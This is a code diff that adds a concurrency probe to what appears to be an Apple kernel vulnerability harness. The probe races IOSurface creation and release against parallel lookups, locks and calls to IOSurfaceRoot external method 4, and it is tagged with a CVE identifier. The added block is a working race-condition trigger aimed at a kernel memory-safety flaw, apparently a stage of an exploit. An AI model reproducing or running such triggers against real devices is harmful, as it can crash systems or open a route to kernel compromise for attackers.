@@ -235,6 +235,55 @@
                  [nzHits componentsJoinedByString:@","]];
             }
 
+            // Phase 1B.3: Concurrent surface registry lookup/create/release timing (CVE-2026-112477)
+            {
+                kp_io_connect_t regConnB = 0;
+                kern_return_t openB = io->serviceOpen(srSvc, mach_task_self(), 0, &regConnB);
+                if (openB == KERN_SUCCESS && regConnB) {
+                    __block int32_t regLuOk = 0, regLuFail = 0, regSel4Ok = 0, regSel4Err = 0, regLockOk = 0;
+                    dispatch_queue_t regQ = dispatch_get_global_queue(DISPATCH_QUEUE_PRIORITY_HIGH, 0);
+                    for (int rr = 0; rr < 24; rr++) {
+                        IOSurfaceRef rSurf = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+                        if (!rSurf) continue;
+                        uint32_t rSid = IOSurfaceGetID(rSurf);
+                        dispatch_group_t rGrp = dispatch_group_create();
+                        dispatch_group_async(rGrp, regQ, ^{
+                            usleep((useconds_t)(rr % 4));
+                            IOSurfaceRef looked = IOSurfaceLookup(rSid);
+                            if (looked) {
+                                uint32_t lSeed = 0;
+                                if (IOSurfaceLock(looked, kIOSurfaceLockReadOnly, &lSeed) == KERN_SUCCESS) {
+                                    __sync_fetch_and_add(&regLockOk, 1);
+                                    IOSurfaceUnlock(looked, kIOSurfaceLockReadOnly, &lSeed);
+                                }
+                                CFRelease(looked);
+                                __sync_fetch_and_add(&regLuOk, 1);
+                            } else {
+                                __sync_fetch_and_add(&regLuFail, 1);
+                            }
+                        });
+                        dispatch_group_async(rGrp, regQ, ^{
+                            usleep((useconds_t)((rr + 1) % 3));
+                            uint64_t luIn = (uint64_t)rSid;
+                            uint8_t *luOutB = (uint8_t *)calloc(1, 0xc68);
+                            if (luOutB) {
+                                size_t luOutSz = 0xc68;
+                                kern_return_t l4 = io->callMethod(regConnB, 4, &luIn, 1, NULL, 0, NULL, NULL, luOutB, &luOutSz);
+                                if (l4 == KERN_SUCCESS) __sync_fetch_and_add(&regSel4Ok, 1);
+                                else __sync_fetch_and_add(&regSel4Err, 1);
+                                free(luOutB);
+                            }
+                        });
+                        usleep((useconds_t)(rr % 5));
+                        CFRelease(rSurf);
+                        dispatch_group_wait(rGrp, DISPATCH_TIME_FOREVER);
+                    }
+                    io->serviceClose(regConnB);
+                    [report appendFormat:@"  IOSurfaceRoot registryRace24(112477): lu=(%d/%d) lockOk=%d sel4=(%d/%d)\n",
+                     regLuOk, regLuFail, regLockOk, regSel4Ok, regSel4Err];
+                }
+            }
+
             // Probe IOSurfaceRoot 1-scalar & 2-scalar signatures across exact output shapes using real surfaceID
             // (excluding release sel[1], guarded by 2500ms watchdog)
             IOSurfaceRef probeSurf = IOSurfaceCreate((__bridge CFDictionaryRef)props);
